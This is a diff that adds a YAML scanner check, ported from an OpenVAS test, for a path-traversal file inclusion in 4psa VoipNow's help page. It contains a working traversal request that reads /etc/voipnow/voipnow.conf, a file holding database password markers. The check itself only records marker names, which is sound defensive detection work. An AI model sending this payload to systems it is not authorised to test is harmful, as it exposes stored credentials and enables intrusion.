@@ -1,0 +1,94 @@
+# 4psa VoipNow help/index.php "screen" local file inclusion (no CVE)
+#
+# VoipNow before 2.4 builds the path of a help screen from the screen parameter of /help/index.php without
+# removing "../", so the page includes and prints /etc/voipnow/voipnow.conf.
+#
+# Detection (QoD 75, nothing is changed):
+#   1. GET / : a VOIPNOW= cookie and a "Server: voipnow" header identify the product.
+#   2. Control: GET /help/index.php?screen=<traversal to a random absent file under /etc/voipnow> must not
+#      carry the configuration markers.
+#   3. GET /help/index.php?screen=../../../../../../../../etc/voipnow/voipnow.conf : the reply holds the
+#      VOIPNOWCALLAPID_RC_D, VOIPNOW_ROOT_D, "Database location" and DB_PASSWD markers of the configuration
+#      file. Only a marker name is recorded, never the file content.
+#
+# The raw request is sent with tcp_connect because an HTTP client would normalise the "../" sequences.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_4psa_voipnow_lfi_vuln.nasl (GPL-2.0-only);
+# improvement: a random-absent-file control.
+uid: 80ecc681-eae9-42ad-b881-5a898bc61fae
+name: "4psa VoipNow help/index.php screen parameter local file inclusion"
+description: |
+  VoipNow before 2.4 builds the path of a help page from the screen parameter of /help/index.php without
+  removing "../" sequences. The check first identifies the product from its VOIPNOW session cookie and its
+  Server header, then requests a traversal to the VoipNow configuration file and reports the server when the
+  reply carries the configuration's variable names. The same request for a random absent file must not
+  return them. Only a marker name is recorded.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [voipnow, 4psa, php, lfi, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_str(10) }
+
+  - id: gate
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET / HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    store_as: gate
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: init-lfi
+    action: set_var
+    var_name: lfi
+    var_value: {connected: false, banner: ""}
+
+  - id: ctl
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /help/index.php?screen=../../../../../../../../etc/voipnow/{{rnd.name}}.conf HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'gate.connected && type_of(gate.banner) == "string" && stridx(gate.banner, "VOIPNOW=") >= 0 && stridx(tolower(gate.banner), "server: voipnow") >= 0'
+    store_as: ctl
+
+  - id: lfi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /help/index.php?screen=../../../../../../../../etc/voipnow/voipnow.conf HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && stridx(ctl.banner, "VOIPNOW_ROOT_D") < 0 && stridx(ctl.banner, "DB_PASSWD") < 0'
+    store_as: lfi
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(lfi.banner) == "string" { lfi.banner } else { "" };
+      #{ ok: stridx(b, "VOIPNOWCALLAPID_RC_D") >= 0 && stridx(b, "VOIPNOW_ROOT_D") >= 0 && stridx(b, "Database location") >= 0 && stridx(b, "DB_PASSWD") >= 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "4psa VoipNow help/index.php local file inclusion"
+        description: "The screen parameter of /help/index.php returned the VoipNow configuration file for a traversal path, while a random absent file did not: the page includes files outside its help folder."
+        remediation: "Upgrade VoipNow to version 2.4 or later."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "/help/index.php?screen=../../../../../../../../etc/voipnow/voipnow.conf returned the VOIPNOW_ROOT_D and DB_PASSWD markers"
